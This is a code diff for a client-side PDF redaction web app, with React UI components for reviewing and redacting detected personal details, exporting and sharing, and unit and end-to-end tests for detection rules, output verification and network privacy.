+          {pending.length > 0 && (
+            <div className="sticky top-0 z-10 flex flex-wrap items-center gap-2 border-b border-rule bg-paper px-4 py-2.5">
+              {selectedPending.length > 0 ? (
+                <button
+                  type="button"
+                  onClick={() => {
+                    onAccept(selectedPending);
+                    setSelected(new Set());
+                  }}
+                  className={`${btn.secondary} ${btn.small}`}
+                >
+                  Redact selected ({selectedPending.length})
+                </button>
+              ) : pending.length > 1 ? (
+                <button type="button" onClick={() => onAccept(pending)} className={`${btn.secondary} ${btn.small}`}>
+                  Redact all {pending.length}
+                </button>
+              ) : null}
+              <button type="button" onClick={showNext} className={`${btn.quiet} ${btn.small}`}>
+                Next finding
+              </button>
+              <p className="basis-full text-[13px] text-ink-2" data-testid="keep-needed">
+                These are suggestions, not instructions. Keep anything the person you're sending it to needs to check.
+              </p>
+            </div>
+          )}
+
+          {CATEGORY_ORDER.map((category) => {
+            const items = candidates.filter((c) => c.category === category);
+            if (items.length === 0) return null;
+            const pendingHere = items.filter((c) => statusOf(c) === 'pending');
+            return (
+              <section key={category} aria-label={CATEGORY_LABELS[category]} data-testid={`category-${category}`} className="border-b border-rule">
+                <div className="flex items-baseline justify-between px-4 pt-3 pb-1">
+                  <h3 className="font-semibold">
+                    {CATEGORY_LABELS[category]} <span className="font-normal text-ink-2">{items.length}</span>
+                  </h3>
+                  {pendingHere.length > 1 && (
+                    <button type="button" onClick={() => onAccept(pendingHere)} className={`${link} text-[13px]`}>
+                      Redact these {pendingHere.length}
+                    </button>
+                  )}
+                </div>
+                <ul>
+                  {items.map((c) => (
+                    <SuggestionRow
+                      key={c.id}
+                      c={c}
+                      status={statusOf(c)}
+                      checked={selected.has(c.id)}
+                      onCheck={(on) => toggle(c.id, on)}
+                      onAccept={() => onAccept([c])}
+                      onReject={() => onReject(c)}
+                      onRestore={() => onRestore(c)}
+                      onShow={() => {
+                        setLastShown(c.id);
+                        onShow(c);
+                      }}
+                      revealed={revealed.has(c.id)}
+                      onToggleReveal={() =>
+                        setRevealed((r) => {
+                          const next = new Set(r);
+                          if (!next.delete(c.id)) next.add(c.id);
+                          return next;
+                        })
+                      }
+                    />
+                  ))}
+                </ul>
+              </section>
+            );
+          })}
+
+          <div className="flex flex-col gap-2 px-4 py-4 text-[13px] text-ink-2">
+            <p>
+              Suggestions come from patterns checked on this device. A match doesn't prove a number is real, and some
+              details can be missed, especially names, addresses and amounts. Look over every page before exporting.
+            </p>
+            <a href={MISSED_URL} onClick={openingExternalApp} className={link} data-testid="report-missed">
+              Did we miss something? Tell us what kind (never the details)
+            </a>
+          </div>
+        </>
+      )}
+    </div>
+  );
+}
+
+function Notices({
+  scan,
+  barcodes,
+  candidates,
+  ocr,
+  onRunOcr,
+}: {
+  scan: Extract<ScanState, { status: 'done' }>;
+  barcodes: BarcodeScanState;
+  candidates: DetectionCandidate[];
+  ocr: OcrState;
+  onRunOcr: () => void;
+}) {
+  const { pageText, imageRegions } = scan.result;
+  const scanned = pageText.flatMap((s, i) => (s === 'has-text' ? [] : [i]));
+  const mixed = pageText.flatMap((s, i) => (s === 'has-text' && imageRegions[i]?.length ? [i] : []));
+  const needsOcr = scanned.length > 0 || mixed.length > 0;
+  const textPages = pageText.length - scanned.length;
+  return (
+    <>
+      {scanned.length > 0 && (
+        <p className={notice.warn} data-testid="scan-warning">
+          {scanned.length === 1 ? 'Page' : 'Pages'} {listPages(scanned)} {scanned.length === 1 ? 'is a scan' : 'are scans'} (a
+          picture of a page), so we read {scanned.length === 1 ? 'it' : 'them'} with the image reader. That can miss things.
+          Please look {scanned.length === 1 ? 'it' : 'them'} over and box anything left.
+        </p>
+      )}
+      {mixed.length > 0 && ocr.status !== 'done' && (
+        <p className={notice.info} data-testid="image-warning">
+          {mixed.length === 1 ? 'Page' : 'Pages'} {listPages(mixed)} also {mixed.length === 1 ? 'has' : 'have'} images (photos,
+          scanned cards or QR codes). Reading the text inside them next.
+        </p>
+      )}
+      {barcodes.status === 'scanning' && (
+        <p role="status" className="text-ink-2" data-testid="barcode-progress">
+          Looking for QR codes, barcodes and photos: page {barcodes.done + 1} of {barcodes.total}…
+        </p>
+      )}
+      {barcodes.status === 'partial' && (
+        <p role="alert" className={notice.error} data-testid="barcode-partial">
+          QR code check finished with a gap: {barcodes.failedPages.length === 1 ? 'page' : 'pages'} {listPages(barcodes.failedPages)}{' '}
+          couldn't be checked. Please look at {barcodes.failedPages.length === 1 ? 'it' : 'them'} and box any codes you see yourself.
+        </p>
+      )}
+      {barcodes.status === 'error' && (
+        <p role="alert" className={notice.error}>
+          {navigator.onLine
+            ? 'Checking for QR codes and barcodes failed. Please box any you see yourself.'
+            : "The QR code reader couldn't download because you're offline. Box any codes you see yourself, or reconnect and open the file again."}
+        </p>
+      )}
+      {(needsOcr || ocr.status !== 'idle') && <OcrCard ocr={ocr} onRun={onRunOcr} />}
+      {textPages > 0 && candidates.length === 0 && barcodes.status !== 'scanning' && (
+        <div className={notice.info} data-testid="no-detections-box">
+          <p data-testid="no-detections">No sensitive data detected. Please box anything we missed.</p>
+        </div>
+      )}
+    </>
+  );
+}
+
+/**
+ * The image reader's progress. It starts by itself, so this is mostly a
+ * progress report: named stages and a bar that only moves when a page is
+ * done (labour illusion, but honest), and a note that you can keep working.
+ */
+function OcrCard({ ocr, onRun }: { ocr: OcrState; onRun: () => void }) {
+  if (ocr.status === 'running') {
+    const fraction = ocr.loadingEngine ? 0 : ocr.done / Math.max(1, ocr.total);
+    return (
+      <div role="status" aria-live="polite" className={notice.info} data-testid="ocr-progress">
+        <p className="font-semibold">
+          {ocr.loadingEngine
+            ? 'Getting the image reader ready…'
+            : `${ocr.deep ? 'Scanning deeper' : 'Reading text in images'}: ${ocr.total === 1 ? 'page' : `${Math.min(ocr.done + 1, ocr.total)} of ${ocr.total}`}…`}
+        </p>
+        <div aria-hidden className="mt-2 h-1.5 overflow-hidden rounded-full bg-paper">
+          <div
+            className={`h-full rounded-full bg-ink transition-[width] duration-500 ease-out ${ocr.loadingEngine ? 'scan-sweep w-1/4' : ''}`}
+            style={ocr.loadingEngine ? undefined : { width: `${Math.max(6, fraction * 100)}%` }}
+          />
+        </div>
+        <p className="mt-1.5 text-[13px] text-ink-2">
+          {ocr.loadingEngine
+            ? 'First time only: about 7 MB from this site. Nothing is uploaded.'
+            : 'Takes a few seconds a page. You can start boxing meanwhile.'}
+        </p>
+      </div>
+    );
+  }
+  if (ocr.status === 'done') {
+    return (
+      <p className={notice.info} data-testid="ocr-done">
+        {ocr.deep
+          ? `Deeper scan done: ${ocr.found === 0 ? 'nothing new found' : `${ocr.found} new ${ocr.found === 1 ? 'suggestion' : 'suggestions'} added`}.`
+          : `Read text in ${ocr.areas} image ${ocr.areas === 1 ? 'area' : 'areas'}: ${ocr.found} ${ocr.found === 1 ? 'suggestion' : 'suggestions'} added.`}{' '}
+        Reading images is less reliable than reading text, so check those areas yourself too.
+      </p>
+    );
+  }
+  if (ocr.status === 'error') {
+    return (
+      <div className={notice.error}>
+        <p role="alert">
+          {ocr.offline
+            ? "The image reader couldn't download. It comes from this site the first time it's needed, and you seem to be offline. Reconnect, then tap Try again."
+            : `Reading images failed: ${ocr.message}`}
+        </p>
+        <button type="button" onClick={onRun} className={`${btn.secondary} ${btn.small} mt-2`}>
+          Try again
+        </button>
+      </div>
+    );
+  }
+  return (
+    <p className="text-ink-2" data-testid="ocr-queued">
+      Up next: reading text inside images…
+    </p>
+  );
+}
+
+/** "Missed something?": what to do when a detail wasn't suggested. */
+function MissedCard({ deepDone, onDeepScan, onClose }: { deepDone: boolean; onDeepScan: () => void; onClose: () => void }) {
+  return (
+    <div className="fade-in border-b border-rule bg-sticky/70 px-4 py-3" data-testid="missed-card">
+      <div className="flex items-start justify-between gap-3">
+        <p className="font-semibold">Happens to the best of us.</p>
+        <button type="button" onClick={onClose} aria-label="Close" className={`${btn.icon} -mt-1.5 -mr-2 size-8`}>
+          <Icon name="close" className="size-4" />
+        </button>
+      </div>
+      <ol className="mt-1.5 list-decimal space-y-1.5 pl-5">
+        <li>
+          {deepDone ? 'Already scanned deeper. Try once more if the page is faint:' : 'Scan deeper. Every page is read again as a picture, which catches text in scans, stamps and odd fonts. Slower, but thorough.'}
+          <div className="mt-1.5">
+            <button type="button" onClick={onDeepScan} className={`${btn.primary} ${btn.small}`}>
+              Scan deeper
+            </button>
+          </div>
+        </li>
+        <li>Still not there? Drag a box over it yourself. Boxes you draw are always removed.</li>
+      </ol>
+      <p className="mt-2">
+        <a href={MISSED_URL} onClick={openingExternalApp} className={`${link} text-[13px]`}>
+          Tell us what kind we missed (never the details)
+        </a>
+      </p>
+    </div>
+  );
+}
+
+function SuggestionRow(props: {
+  c: DetectionCandidate;
+  status: CandidateStatus;
+  checked: boolean;
+  onCheck: (on: boolean) => void;
+  onAccept: () => void;
+  onReject: () => void;
+  onRestore: () => void;
+  onShow: () => void;
+  revealed: boolean;
+  onToggleReveal: () => void;
+}) {
+  const { c, status } = props;
+  return (
+    <li
+      data-testid="suggestion"
+      data-status={status}
+      data-category={c.category}
+      className="flex items-start gap-3 px-4 py-2 hover:bg-shade"
+    >
+      {status === 'pending' ? (
+        <input
+          type="checkbox"
+          checked={props.checked}
+          onChange={(e) => props.onCheck(e.target.checked)}
+          aria-label={`Select ${c.matchedText}`}
+          className="mt-1 size-4 shrink-0 accent-ink"
+        />
+      ) : status === 'accepted' ? (
+        <span aria-hidden className="mt-1.5 h-2.5 w-4 shrink-0 bg-redact" />
+      ) : (
+        <span aria-hidden className="mt-1.5 h-2.5 w-4 shrink-0" />
+      )}
+      <button type="button" onClick={props.onShow} className="min-w-0 flex-1 text-left" aria-label={`Show on page ${c.page + 1}`}>
+        <span className="block font-mono text-[13px] [overflow-wrap:anywhere]">
+          {status === 'accepted' && !props.revealed ? (
+            // Once marked, the value is hidden here too (screen sharing, people
+            // looking over a shoulder). "Show" brings it back.
+            <>
+              <span aria-hidden className="rounded-[1px] bg-redact text-transparent select-none">
+                {c.matchedText.replace(/\S/g, 'x')}
+              </span>
+              <span className="sr-only">Hidden</span>
+            </>
+          ) : (
+            <span
+              className={[
+                status === 'pending' ? '-mx-0.5 box-decoration-clone bg-hl/60 px-0.5' : '',
+                status === 'rejected' ? 'text-ink-2 line-through' : '',
+              ].join(' ')}
+            >
+              {c.matchedText}
+            </span>
+          )}
+        </span>
+        <span className="mt-0.5 block text-[13px] text-ink-2">
+          Page {c.page + 1}, {reason(c)}
+          {c.fromImage ? ', read from an image' : ''}
+          <span className="sr-only">. Status: </span>
+          <span className="sr-only" data-testid="finding-status">
+            {STATUS_WORD[status]}
+          </span>
+        </span>
+      </button>
+      <div className="flex shrink-0 items-center gap-1">
+        {status === 'pending' && (
+          <>
+            <button type="button" onClick={props.onAccept} className={`${btn.secondary} ${btn.small}`} aria-label={`Redact ${c.matchedText}`}>
+              Redact
+            </button>
+            <button type="button" onClick={props.onReject} className={`${btn.quiet} ${btn.small} text-ink-2`} aria-label={`Ignore ${c.matchedText}`}>
+              Ignore
+            </button>
+          </>
+        )}
+        {status === 'accepted' && (
+          <>
+            <span className="py-1 text-[13px] text-ink-2">Marked</span>
+            <button
+              type="button"
+              onClick={props.onToggleReveal}
+              aria-pressed={props.revealed}
+              aria-label={props.revealed ? 'Hide this detail' : 'Show this detail'}
+              className={`${link} py-1 text-[13px]`}
+            >
+              {props.revealed ? 'Hide' : 'Show'}
+            </button>
+          </>
+        )}
+        {status === 'rejected' && (
+          <button type="button" onClick={props.onRestore} className={`${link} py-1 text-[13px]`} aria-label="Ignored. Restore">
+            Restore
+          </button>
+        )}
+      </div>
+    </li>
+  );
+}
+
+/** Why this was suggested, in plain words. */
+function reason(c: DetectionCandidate): string {
+  if (c.evidence) return c.evidence.charAt(0).toLowerCase() + c.evidence.slice(1);
+  if (c.category === 'barcode') return 'code decoded';
+  if (c.category === 'image') return 'image area';
+  if (c.validation === 'format-and-checksum') return 'checksum valid';
+  return c.category === 'name' || c.category === 'dob' ? 'next to its label' : 'format matches';
 }
 ```
 
@@ -2209,7 +4342,7 @@ export function ExportDialog({ fileName, pageCount, boxCount, pendingSuggestions
               <span id="file-name-hint" className={`mt-1 block text-[13px] ${namePrivate ? 'font-semibold text-error' : 'text-ink-2'}`}>
                 {namePrivate
                   ? 'This name seems to contain a private detail. Change it before you share.'
-                  : 'The name travels with the file. Take out anything private.'}
+                  : "Your file's own name isn't reused, since names often hold private details. Rename it if you like."}
               </span>
             </label>
             <div className="mt-6 flex flex-col-reverse gap-2 sm:flex-row sm:justify-end">
@@ -2254,6 +4387,9 @@ interface Props {
  */
 export function OutputPreview({ result, onBack }: Props) {
   const [doc, setDoc] = useState<OpenedPdf | null>(null);
+  const [previewFailed, setPreviewFailed] = useState(false);
+  // On phones the report folds away, so the preview of the actual file gets the room.
+  const [reportOpen, setReportOpen] = useState(() => window.matchMedia('(min-width: 768px)').matches);
   const [width, setWidth] = useState(0);
   const scroller = useRef<HTMLDivElement>(null);
   const [saved, setSaved] = useState(false);
@@ -2263,11 +4399,14 @@ export function OutputPreview({ result, onBack }: Props) {
   useEffect(() => {
     let live = true;
     let opened: OpenedPdf | null = null;
-    openPdf(result.bytes, { fileName: result.fileName }).then((d) => {
-      opened = d;
-      if (live) setDoc(d);
-      else void d.close();
-    });
+    openPdf(result.bytes, { fileName: result.fileName }).then(
+      (d) => {
+        opened = d;
+        if (live) setDoc(d);
+        else void d.close();
+      },
+      () => live && setPreviewFailed(true),
+    );
     return () => {
       live = false;
       void opened?.close();
@@ -2360,9 +4499,22 @@ export function OutputPreview({ result, onBack }: Props) {
         {/* The verification report reads like a receipt: what was checked, and what was found. */}
         <section
           aria-labelledby="report-title"
-          className="max-h-[45vh] shrink-0 overflow-y-auto border-b border-manila-edge bg-manila p-4 sm:p-6 md:max-h-none md:w-[400px] md:border-r md:border-b-0"
+          className="max-h-[60vh] shrink-0 overflow-y-auto border-b border-manila-edge bg-manila px-4 py-2.5 sm:px-6 md:max-h-none md:w-[400px] md:border-r md:border-b-0 md:py-6"
           data-testid="verification"
         >
+          <button
+            type="button"
+            onClick={() => setReportOpen((o) => !o)}
+            aria-expanded={reportOpen}
+            aria-controls="report-body"
+            className="flex w-full items-center justify-between gap-3 py-1 text-left font-mono text-[14px] font-bold md:hidden"
+          >
+            <span className={passed ? 'text-pass' : 'text-error'}>
+              {passedCount} of {checks.length} checks passed
+            </span>
+            <span className="font-sans text-[13px] font-medium text-ink underline underline-offset-4">{reportOpen ? 'Hide report' : 'See report'}</span>
+          </button>
+          <div id="report-body" className={reportOpen ? 'mt-2 md:mt-0' : 'hidden md:block'}>
           {/* The report is a till receipt: each check prints in turn, then the stamp lands (peak-end). */}
           <div className="receipt relative bg-white px-4 pt-5 pb-7 font-mono text-[14px] shadow-[0_6px_16px_rgb(0_0_0/0.15)]">
             <h3 id="report-title" className="text-[13px] font-bold tracking-[0.16em] uppercase">
@@ -2414,13 +4566,20 @@ export function OutputPreview({ result, onBack }: Props) {
           </div>
           <p className="mt-4 text-[14px] text-ink-2">
             These checks prove the file has no original text or hidden data. They can't tell whether you boxed everything
-            sensitive. Look through every page on the right before sharing.
+            sensitive. Look through every page of the preview before sharing.
           </p>
           {result.minDpi < 140 && (
             <p className="mt-2 text-[13px]">Some large pages were saved at {result.minDpi} DPI to fit your device's memory.</p>
           )}
+          </div>
         </section>
         <div ref={scroller} className="min-h-0 flex-1 overflow-auto bg-desk" data-testid="preview-scroller">
+          {previewFailed && (
+            <p role="alert" className="m-6 max-w-md bg-paper p-4 text-[14px]">
+              The preview couldn't be drawn on this device, but the file passed every check above. Open it after downloading
+              and look through each page before you share it.
+            </p>
+          )}
           {doc && column > 0 && (
             <div className="flex flex-col items-center gap-6 py-6">
               {doc.info.pages.map((p) => {
@@ -2492,6 +4651,8 @@ interface Props {
 
 const SUBJECT = 'Document (private details blacked out)';
 const BODY = "Hi,\n\nI've attached the document. Private details have been blacked out.\n";
+/** Opens the mail app with a subject and note only: no file details. */
+const MAILTO = `mailto:?subject=${encodeURIComponent(SUBJECT)}&body=${encodeURIComponent(BODY)}`;
 
 /**
  * "Send it" row on the finished screen.
@@ -2543,8 +4704,14 @@ export function ShareBar({ file, onSave }: Props) {
       window.open(`https://mail.google.com/mail/?${q}`, '_blank', 'noopener,noreferrer');
       setHint(<>Saved {where} to your downloads. In the Gmail draft, click the paperclip and pick it.</>);
     } else {
+      // Save first, then hand over to the mail app a moment later: some
+      // browsers drop one of the two if both happen in the same instant.
       openingExternalApp();
-      setHint(<>Saved {where} to your downloads. Attach it to the email that just opened.</>);
+      window.setTimeout(() => {
+        openingExternalApp();
+        window.location.href = MAILTO;
+      }, 400);
+      setHint(<>Saved {where} to your downloads. Attach it to the email that opens.</>);
     }
   }
 
@@ -2583,14 +4750,7 @@ export function ShareBar({ file, onSave }: Props) {
             <Tile label="Gmail" onClick={() => openApp('gmail')} mark={<Mark app="gmail" className="size-12" />} />
           </li>
           <li>
-            <a
-              href={`mailto:?subject=${encodeURIComponent(SUBJECT)}&body=${encodeURIComponent(BODY)}`}
-              onClick={() => openApp('email')}
-              className={tileClass}
-            >
-              <Mark app="email" className="size-12" />
-              <span>Email</span>
-            </a>
+            <Tile label="Email" onClick={() => openApp('email')} mark={<Mark app="email" className="size-12" />} />
           </li>
           {canShareFiles && !menuFailed && (
             <li>
@@ -2695,16 +4855,17 @@ export function PrivacyPage({ onClose }: { onClose: () => void }) {
         <Section title="Your file never leaves this device">
           <p>
             {BRAND.name} is a web page that does all its work inside your browser tab. There is no {BRAND.name} server that receives
-            files, no account, and no analytics. The page's security policy only lets it talk to the site it came from,
-            and the only things it fetches from there are its own program files.
+            files, no account, and no analytics. The page's security policy blocks it from talking to any other site, and
+            the site it comes from is plain files with nothing that could accept an upload. The only things the page fetches
+            from there are its own program files.
           </p>
           <Check>
             Open your browser's developer tools (F12), choose the Network tab, then open a PDF and redact it. You'll see
             the page's own files load. You won't see your PDF, its text, or anything about it being sent.
           </Check>
           <Check>
-            Load {BRAND.name}, then turn off Wi-Fi or mobile data. Open a PDF, redact it and export it. Everything still works,
-            because nothing needs the internet. (The readers for QR codes and for text in images come from {BRAND.name}'s own site. On a computer they download in the background as soon as the page opens. On a phone the image reader downloads the first time you open a scan, so that first time needs a connection, and the app tells you if it couldn't.)
+            Load {BRAND.name}, then turn off Wi-Fi or mobile data. Open a PDF, redact it and export it. Opening, boxing and exporting
+            still work, because none of them needs the internet. (The readers for QR codes and for text in images come from {BRAND.name}'s own site. On a computer they download in the background as soon as the page opens. On a phone the image reader downloads the first time you open a scan, so that first time needs a connection, and the app tells you if it couldn't.)
           </Check>
         </Section>
 
@@ -2784,6 +4945,9 @@ function Check({ children }: { children: React.ReactNode }) {
 ```ts
 import { useEffect, useRef, type RefObject } from 'react';
 
+/** Open dialogs, newest last. Only the top one handles keys, so a dialog over a dialog closes alone. */
+const stack: HTMLElement[] = [];
+
 const FOCUSABLE = 'a[href], button:not([disabled]), input:not([disabled]), select:not([disabled]), textarea:not([disabled]), [tabindex]:not([tabindex="-1"])';
 
 /**
@@ -2806,7 +4970,9 @@ export function useFocusTrap(box: RefObject<HTMLElement | null>, opts: { onEscap
     const first = initial?.current ?? el.querySelector<HTMLElement>(FOCUSABLE);
     (first ?? el).focus({ preventScroll: true });
 
+    stack.push(el);
     const onKey = (e: KeyboardEvent) => {
+      if (stack[stack.length - 1] !== el) return;
       if (e.key === 'Escape' && escape.current) {
         e.stopPropagation();
         escape.current();
@@ -2831,6 +4997,7 @@ export function useFocusTrap(box: RefObject<HTMLElement | null>, opts: { onEscap
     document.addEventListener('keydown', onKey, true);
     return () => {
       document.removeEventListener('keydown', onKey, true);
+      stack.splice(stack.indexOf(el), 1);
       if (before && before.isConnected) before.focus({ preventScroll: true });
     };
   }, [box, initial]);
@@ -2878,9 +5045,404 @@ export function newId(): string {
 
 ---
 
+# Tests added in review rounds, in full
+
+## `tests/unit/round2Rules.test.ts`
+
+```ts
+/** Regression tests for the detection bugs found in review round 2 (GPT, Gemini). */
+import { describe, expect, it } from 'vitest';
+import { findMatches } from '../../src/detect/match';
+import { ocrAadhaar, ocrPan, plausibleDate } from '../../src/detect/rules';
+
+const found = (text: string) => findMatches(text).map((m) => [m.rule.category, m.text]);
+
+describe('addresses', () => {
+  it('finds an address with numbers but no commas', () => {
+    expect(found('Address: Flat 402 Sunshine Heights Pune 411006')).toContainEqual(['address', 'Flat 402 Sunshine Heights Pune 411006']);
+    expect(found('Address: 123 MG Road Bengaluru 560001')).toContainEqual(['address', '123 MG Road Bengaluru 560001']);
+  });
+  it('stops at a column break instead of taking in the next column', () => {
+    const hits = found('Address: 12 MG Road Pune\tPay date: 30/11/2026');
+    expect(hits).toContainEqual(['address', '12 MG Road Pune']);
+  });
+});
+
+describe('names after a title', () => {
+  it.each([
+    ['Customer Name: Mr. Rohan Mehta', 'Rohan Mehta'],
+    ['Name: Smt Asha Testuser', 'Asha Testuser'],
+    ['Name: DR. Neha Kulkarni', 'Neha Kulkarni'],
+  ])('%s', (text, name) => {
+    expect(found(text)).toContainEqual(['name', name]);
+  });
+});
+
+describe('dates of birth', () => {
+  it('reads months in capitals', () => {
+    expect(found('DOB: 14 AUG 1995')).toEqual([['dob', '14 AUG 1995']]);
+    expect(found('Date of Birth: 15-AUG-1992')).toEqual([['dob', '15-AUG-1992']]);
+  });
+  it('rejects days that do not exist', () => {
+    for (const d of ['31/02/2020', '29/02/2019', '31/04/2024', '30 Feb 1990']) expect(plausibleDate(d), d).toBe(false);
+    for (const d of ['29/02/2024', '30/04/2024', '14/08/1995', '29 Feb 2000']) expect(plausibleDate(d), d).toBe(true);
+  });
+});
+
+describe('OCR look-alikes', () => {
+  it('does not read ordinary words as a PAN or an Aadhaar number', () => {
+    expect(ocrPan('DISABILITY')).toBeNull();
+    expect(ocrAadhaar('IIOO SSBB GGZZ')).toBeNull();
+  });
+  it('still fixes a few misread characters', () => {
+    expect(ocrPan('ABCPM1Z34Q')).toBe('ABCPM1234Q');
+  });
+});
+```
+
+## `tests/unit/verifyFixtures.test.ts`
+
+```ts
+/**
+ * The in-browser verifier must reject files that still carry active content.
+ * Here it is pointed at untouched fixtures that have annotations, scripts,
+ * form fields, metadata and attachments: every one must fail.
+ */
+import { readFileSync } from 'node:fs';
+import { describe, expect, it } from 'vitest';
+import { openPdf } from '../../src/pdf/load';
+import { verifyOutput } from '../../src/export/verify';
+
+const fixture = (name: string) => new Uint8Array(readFileSync(new URL(`../fixtures/${name}`, import.meta.url)));
+
+async function verify(name: string) {
+  const bytes = fixture(name);
+  const doc = await openPdf(bytes.slice(), { fileName: name });
+  const pages = doc.info.pages.map((p) => ({ index: p.index, rotation: p.rotation }));
+  const sourcePages = doc.info.pages;
+  await doc.close();
+  return verifyOutput(bytes, pages, sourcePages);
+}
+
+describe('the verifier rejects files that were never redacted', () => {
+  it.each([
+    ['08-annotations-and-javascript.pdf', ['no-active-content']],
+    ['09-form-fields.pdf', ['no-active-content']],
+    ['10-metadata-and-attachment.pdf', ['no-metadata', 'no-active-content']],
+    ['05-fake-pii.pdf', ['no-text']],
+  ])('%s', async (name, mustFail) => {
+    const result = await verify(name);
+    expect(result.passed).toBe(false);
+    const failed = result.checks.filter((c) => !c.passed).map((c) => c.id);
+    for (const id of mustFail) expect(failed).toContain(id);
+  });
+});
+
+describe('cancelling during the final check', () => {
+  // GPT round 2, H1: Cancel pressed while the new file is being checked must
+  // stop the export, never let it finish and offer a download. The signal
+  // below "presses Cancel" the Nth time the checker looks at it, so every
+  // point where it looks is covered, from opening the file to the last page.
+  function cancelAfter(looks: number) {
+    const real = new AbortController();
+    let seen = 0;
+    const signal = {
+      get aborted() {
+        if (++seen >= looks) real.abort();
+        return real.signal.aborted;
+      },
+      addEventListener: (...a: Parameters<AbortSignal['addEventListener']>) => real.signal.addEventListener(...a),
+      removeEventListener: (...a: Parameters<AbortSignal['removeEventListener']>) => real.signal.removeEventListener(...a),
+    } as unknown as AbortSignal;
+    return { signal, looks: () => seen };
+  }
+
+  it('stops with a cancel wherever Cancel lands', async () => {
+    const bytes = fixture('12-large-100-pages.pdf');
+    const doc = await openPdf(bytes.slice(), { fileName: 'large.pdf' });
+    const pages = doc.info.pages.map((p) => ({ index: p.index, rotation: p.rotation }));
+    const sourcePages = doc.info.pages;
+    await doc.close();
+    // How many times a full, uncancelled check looks at the signal.
+    const counter = cancelAfter(Infinity);
+    await verifyOutput(bytes, pages, sourcePages, counter.signal);
+    const total = counter.looks();
+    expect(total).toBeGreaterThan(100); // at least once per page
+    for (const n of [1, 2, 3, 4, 5, 50, total - 1, total]) {
+      await expect(verifyOutput(bytes, pages, sourcePages, cancelAfter(n).signal), `Cancel at look ${n}`).rejects.toMatchObject({ name: 'AbortError' });
+    }
+  });
+});
+```
+
+## `tests/unit/barcodeScan.test.ts`
+
+```ts
+import { describe, expect, it } from 'vitest';
+import { scanEveryPage } from '../../src/state/useBarcodeScan';
+import type { DetectionCandidate } from '../../src/types/detection';
+
+const code = (page: number) => ({ id: `qr-${page}`, page }) as unknown as DetectionCandidate;
+
+describe('QR and barcode scan over all pages', () => {
+  it('is done only when every page was checked', async () => {
+    const r = await scanEveryPage(3, async (i) => (i === 1 ? [code(1)] : []));
+    expect(r).toEqual({ status: 'done', found: [code(1)] });
+  });
+  it('is partial, naming the pages, when some pages fail', async () => {
+    const r = await scanEveryPage(3, async (i) => {
+      if (i === 2) throw new Error('reader failed');
+      return i === 0 ? [code(0)] : [];
+    });
+    expect(r).toEqual({ status: 'partial', found: [code(0)], failedPages: [2] });
+  });
+  it('is an error when no page could be checked, even if nothing was found', async () => {
+    const r = await scanEveryPage(2, async () => {
+      throw new Error('offline');
+    });
+    expect(r).toEqual({ status: 'error', found: [], failedPages: [0, 1] });
+  });
+  it('returns nothing once cancelled', async () => {
+    let stop = false;
+    const r = await scanEveryPage(3, async () => ((stop = true), []), { cancelled: () => stop });
+    expect(r).toBeNull();
+  });
+});
+```
+
+## `tests/e2e/review-fixes.spec.ts`
+
+```ts
+/**
+ * Fixes from the outside reviews (Gemini, GPT): export trade-offs and file
+ * name, dialogs that hold focus, review wording.
+ */
+import { expect, test } from '@playwright/test';
+import { FAKE } from '../../scripts/fixture-values.ts';
+import { expectPageRendered, openFixture } from './helpers.ts';
+
+test('export says what the new file loses and lets you rename it', async ({ page }) => {
+  await openFixture(page, '05-fake-pii.pdf');
+  await expectPageRendered(page, 1);
+  await page.getByRole('button', { name: 'Export redacted PDF' }).click();
+  const dialog = page.getByRole('dialog', { name: 'Create redacted PDF' });
+  await expect(dialog.getByTestId('export-tradeoffs')).toContainText("won't have a password or a digital signature");
+
+  const name = dialog.getByRole('textbox', { name: 'File name' });
+  await expect(name).toHaveValue('redacted-document.pdf');
+  await name.fill(`statement ${FAKE.pan}`);
+  await expect(dialog).toContainText('seems to contain a private detail');
+  await name.fill('march statement');
+  await expect(dialog).toContainText("isn't reused");
+
+  await dialog.getByRole('button', { name: 'Create redacted PDF' }).click();
+  await expect(page.getByRole('heading', { name: 'Your document is ready to share.' })).toBeVisible({ timeout: 60_000 });
+  const [dl] = await Promise.all([page.waitForEvent('download'), page.getByTestId('download').click()]);
+  expect(dl.suggestedFilename()).toBe('march statement.pdf');
+});
+
+test('dialogs keep keyboard focus inside, close on Escape and hand focus back', async ({ page }) => {
+  await openFixture(page, '05-fake-pii.pdf');
+  await expectPageRendered(page, 1);
+  const opener = page.getByRole('button', { name: 'Export redacted PDF' });
+  await opener.click();
+  const dialog = page.getByRole('dialog', { name: 'Create redacted PDF' });
+  for (let i = 0; i < 12; i++) {
+    await page.keyboard.press('Tab');
+    expect(await dialog.evaluate((d) => d.contains(document.activeElement))).toBe(true);
+  }
+  await page.keyboard.press('Escape');
+  await expect(dialog).toHaveCount(0);
+  await expect(opener).toBeFocused();
+});
+
+test('the Review count says what it counts', async ({ page }) => {
+  await openFixture(page, '05-fake-pii.pdf');
+  await expectPageRendered(page, 1);
+  await expect(page.getByRole('button', { name: 'Review (7 left)' })).toBeVisible();
+  await expect(page.getByTestId('keep-needed')).toContainText('suggestions, not instructions');
+  await page.getByTestId('suggestions-panel').getByRole('button', { name: 'Redact all 7' }).click();
+  await expect(page.getByRole('button', { name: 'Review (all done)' })).toBeVisible();
+  // Marked values are hidden in the list until asked for.
+  await expect(page.getByTestId('suggestions-panel')).not.toContainText(FAKE.pan);
+});
+```
+
+## `tests/e2e/privacy.spec.ts`
+
+```ts
+/**
+ * Network privacy tests. These check the security claim directly:
+ * while a user opens and views a confidential PDF, the page makes no request
+ * to any other origin, never sends data (no POST/PUT), and the browser's
+ * Content Security Policy blocks any attempt to do so.
+ */
+import { expect, test, type Request } from '@playwright/test';
+import { FAKE } from '../../scripts/fixture-values.ts';
+import { collectCspViolations, expectPageRendered, openFixture } from './helpers.ts';
+
+test('viewing a PDF with sensitive data makes no third-party or upload requests', async ({ page, baseURL }) => {
+  const requests: Request[] = [];
+  page.on('request', (r) => requests.push(r));
+  const csp = collectCspViolations(page);
+
+  await openFixture(page, '05-fake-pii.pdf');
+  await expectPageRendered(page, 1);
+  await page.getByRole('button', { name: 'Zoom in' }).click();
+  await expectPageRendered(page, 1);
+
+  const origin = new URL(baseURL!).origin;
+  for (const r of requests) {
+    const url = new URL(r.url());
+    // blob: and data: URLs are in-memory, not network traffic.
+    if (url.protocol === 'blob:' || url.protocol === 'data:') continue;
+    expect(url.origin, `unexpected request to ${r.url()}`).toBe(origin);
+    expect(r.method(), `unexpected ${r.method()} to ${r.url()}`).toBe('GET');
+    const body = r.postData() ?? '';
+    expect(body).not.toContain(FAKE.pan);
+  }
+  expect(csp).toEqual([]);
+});
+
